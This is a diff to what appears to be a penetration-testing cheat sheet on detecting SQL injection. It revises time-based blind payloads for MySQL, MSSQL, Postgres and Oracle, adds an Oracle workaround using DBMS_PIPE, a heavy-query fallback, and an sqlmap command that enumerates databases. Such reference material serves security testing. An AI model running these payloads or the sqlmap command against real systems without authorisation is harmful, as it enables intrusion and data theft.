@@ -35,9 +35,17 @@ probe → observe interpreter reaction → confirm by a second channel. Run
 ```
 '                               → 500 / SQL error string = strong signal
 ' AND '1'='1   vs   ' AND '1'='2 → different responses = boolean injection
-1' AND SLEEP(5)-- -             (MySQL)    1; WAITFOR DELAY '0:0:5'--   (MSSQL)
-' || pg_sleep(5)--             (Postgres)  ' AND 1=DBMS_LOCK.SLEEP(5)-- (Oracle)
+1' AND SLEEP(5)-- -             (MySQL)     1'; WAITFOR DELAY '0:0:5'--   (MSSQL, stacked)
+1' AND 1=(SELECT 1 FROM pg_sleep(5))--     (Postgres)
+1' AND 1=(SELECT CASE WHEN 1=1 THEN DBMS_PIPE.RECEIVE_MESSAGE('a',5) ELSE 1 END FROM dual)--  (Oracle)
 ```
+Match the quoting/comment to the real context (string vs numeric; `-- -` for MySQL).
+**Oracle note:** `DBMS_LOCK.SLEEP` is a *procedure* and cannot sit inside a SQL
+expression — use the `DBMS_PIPE.RECEIVE_MESSAGE('<name>', <secs>)` *function* above
+(it returns a number after blocking for the timeout, so it's valid inside a
+`SELECT`/`CASE`). It needs `EXECUTE` on `SYS.DBMS_PIPE` (granted to `PUBLIC` on many
+older installs); if revoked, fall back to a heavy-query oracle
+(`AND 1=(SELECT COUNT(*) FROM all_objects a, all_objects b, all_objects c)`).
 Error strings fingerprint the DBMS (`ORA-`, `PostgreSQL`, `SQLiteException`,
 `MySQL syntax`). Only after a signal: `sqlmap -u URL --batch --level=2 --risk=2
 --dbms=<detected> --dbs --threads=4` (ghauri is a lighter alternative).
